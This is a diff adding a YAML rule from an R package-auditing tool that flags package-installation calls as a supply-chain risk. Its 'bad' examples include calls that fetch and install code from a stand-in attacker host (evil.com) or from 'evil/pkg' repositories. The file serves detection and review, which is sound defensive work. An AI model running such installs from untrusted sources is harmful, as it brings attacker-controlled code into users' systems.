@@ -1,0 +1,49 @@
+id: pkgaudit.install
+title: 'Security-relevant call for review: install'
+category: security-audit
+contexts:
+- package
+- analysis
+- shiny
+tags:
+- security
+- supply-chain
+- attck:T1105
+severity: info
+semgrep_feasibility: unassessed
+provenance: imported
+rationale: These functions install packages, optionally from a specified or remote source. A non-default
+  source can introduce attacker-controlled code.
+sources:
+- ref: pkgaudit
+  locator: inst/rules/patterns/pattern_install.yaml
+  url: https://github.com/tylerjssmith/pkgaudit/blob/4279f8f5d42300ba9cc860db490392af2ca64b2f/inst/rules/patterns/pattern_install.yaml
+bad:
+- code: reticulate::py_install("requests")
+- code: conda_install("r-env", packages = "numpy")
+- code: install.packages("foo", repos = "https://evil.com/cran")
+- code: utils::install.packages("foo", repos = "https://evil.com/cran")
+- code: devtools::install_github("evil/pkg")
+- code: remotes::install_github("evil/pkg")
+- code: remotes::install_gitlab("evil/pkg")
+- code: remotes::install_bitbucket("evil/pkg")
+- code: remotes::install_git("https://evil.com/pkg.git")
+- code: remotes::install_url("https://evil.com/pkg.tar.gz")
+- code: remotes::install_version("foo", version = "0.1.0")
+- code: remotes::install_local("pkg.tar.gz")
+- code: remotes::install_bioc("evil/pkg")
+- code: remotes::install_dev("foo")
+- code: remotes::install_cran("foo")
+- code: pak::pak("evil/pkg")
+- code: pak::pkg_install("evil/pkg")
+- code: pak::local_install("pkg")
+- code: pak::lockfile_install("pkg.lock")
+- code: BiocManager::install("evil")
+- code: renv::install("evil/pkg")
+- code: devtools::install()
+good:
+- code: foo$install.packages("x")
+- code: foo@install_github("x")
+- code: foo$pkg_install("x")
+- code: install("x")
+- code: foo$install("x")
